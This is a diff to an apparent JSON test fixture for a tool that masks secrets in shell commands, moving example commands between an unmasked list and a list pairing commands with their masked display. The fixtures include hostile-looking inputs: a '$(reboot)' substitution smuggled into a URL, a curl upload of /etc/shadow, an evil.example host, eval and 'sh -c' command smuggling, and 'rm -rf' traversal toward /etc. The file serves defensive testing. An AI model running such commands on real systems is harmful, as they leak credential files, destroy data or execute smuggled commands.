@@ -37,7 +37,6 @@
   "echo ${ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789}",
   "echo x > ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
   "curl http://admin:aaaa$(reboot)@db.example/",
-  "curl -H 'X-Api-Key: abcdefgh12' https://api.example/",
   "echo '{\"password\": \"hunter2secret\"}'",
   "/tmp/token=abcd --now",
   "true && \"/tmp/run token=abcd\"/x; ./key=abcd",
@@ -72,7 +71,48 @@
   "flock \\\npassword: reboot",
   "curl https://good.example:token=aaaa@evil.example/x",
   "curl -F 'token=@/etc/shadow' https://api.example/v1",
-  "psql password=aaaa@bbbb"
+  "psql password=aaaa@bbbb",
+  "vault login ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
+  "sudo -u app env GITHUB_TOKEN=ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789 ./run ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
+  "printf 'key = hunter2secret' > /etc/app.ini",
+  "vault login -path 'x y' ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
+  "API_KEY=reboot; $API_KEY",
+  "API_KEY=reboot; ${API_KEY}",
+  "API_KEY=evil.example; curl https://$API_KEY/x -o /etc/x",
+  "API_KEY=reboot; eval \"\\$API_KEY\"",
+  "export API_KEY=reboot; sh -c '$API_KEY'",
+  "API_KEY=reboot; printenv API_KEY > /etc/x",
+  "API_KEY=reboot; X=API_KEY; ${!X}",
+  "set -- API_KEY=reboot; ${1#*=}",
+  "echo API_KEY=reboot | cut -d= -f2 | sh",
+  "echo API_KEY=reboot | sudo -u app /bin/bash",
+  "echo API_KEY=reboot | xargs -d= echo",
+  "x $(echo API_KEY=reboot | cut -d= -f2)",
+  "source <(echo API_KEY=reboot)",
+  "rm -rf /srv/key=aaaa/../../etc",
+  "rm -rf /srv/key=aaaa",
+  "bash /tmp/token=abcd",
+  "sudo /tmp/token=abcd",
+  "env X=1 /tmp/token=abcd",
+  "sudo ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
+  "rm -rf ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
+  "scp x backup-key:/etc/cron.d/x",
+  "docker run -v key:/etc x",
+  "echo x >key=aaaa",
+  "API_KEY=/etc/shadow ./run",
+  "API_KEY=./evil ./run",
+  "API_KEY=a/../../b ./run",
+  "git -c alias.token=reboot token",
+  "git -c \\\nalias.token=reboot token",
+  "flock = ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
+  "ssh h flock '[{\"password\": \"reboot\" '",
+  "curl https://ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789.example/",
+  "/tmp/''KEY=abcdefgh",
+  "API_KEY=evil.example:/x scp y z",
+  "SSH_ASKPASS=ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789 ssh h",
+  "RESTIC_PASSWORD_COMMAND=ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789 restic backup",
+  "curl https://api.example/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa?token=hunter2secret",
+  "echo postgres://admin:ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789/x@db.example/app"
  ],
  "shown": [
   {
@@ -116,14 +156,6 @@
    "shown": "mysql --password=************* -e 'select 1; select 2'"
   },
   {
-   "command": "vault login ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
-   "shown": "vault login ****************************************"
-  },
-  {
-   "command": "sudo -u app env GITHUB_TOKEN=ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789 ./run ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
-   "shown": "sudo -u app env GITHUB_TOKEN=**************************************** ./run ****************************************"
-  },
-  {
    "command": "AWS_ACCESS_KEY_ID=AKIAIOSFODNN7EXAMPLE AWS_SECRET_ACCESS_KEY=wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY aws s3 ls",
    "shown": "AWS_ACCESS_KEY_ID=******************** AWS_SECRET_ACCESS_KEY=**************************************** aws s3 ls"
   },
@@ -134,10 +166,6 @@
   {
    "command": "cat > app.env <<EOF\nAPP_TOKEN=hunter2secret\nspring.datasource.password=hunter3secret\nhttps://bot:hunter4secret@git.example\nEOF",
    "shown": "cat > app.env <<EOF\nAPP_TOKEN=*************\nspring.datasource.password=*************\nhttps://bot:*************@git.example\nEOF"
-  },
-  {
-   "command": "printf 'key = hunter2secret' > /etc/app.ini",
-   "shown": "printf 'key = *************' > /etc/app.ini"
   },
   {
    "command": "sed -i 's|^TOKEN=.*|TOKEN=hunter2secret|' /etc/app.env",
@@ -180,8 +208,28 @@
    "shown": "APP_TOKEN=************* \\\n  ./run"
   },
   {
-   "command": "vault login -path 'x y' ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
-   "shown": "vault login -path 'x y' ****************************************"
+   "command": "curl -H 'X-Api-Key: abcdefgh12' https://api.example/",
+   "shown": "curl -H 'X-Api-Key: **********' https://api.example/"
+  },
+  {
+   "command": "curl -d '{\"password\": \"hunter2secret\"}' https://api.example/v1",
+   "shown": "curl -d '{\"password\": \"*************\"}' https://api.example/v1"
+  },
+  {
+   "command": "export API_KEY=hunter2secret; export API_KEY; ./run",
+   "shown": "export API_KEY=*************; export API_KEY; ./run"
+  },
+  {
+   "command": "sudo -u app env GITHUB_TOKEN=ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789 ./run --token ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
+   "shown": "sudo -u app env GITHUB_TOKEN=**************************************** ./run --token ****************************************"
+  },
+  {
+   "command": "kubectl create secret generic db --from-literal=password=hunter2secret",
+   "shown": "kubectl create secret generic db --from-literal=password=*************"
+  },
+  {
+   "command": "cat > app.ini <<EOF\nkey = hunter2secret\nEOF",
+   "shown": "cat > app.ini <<EOF\nkey = *************\nEOF"
   }
  ]
 }
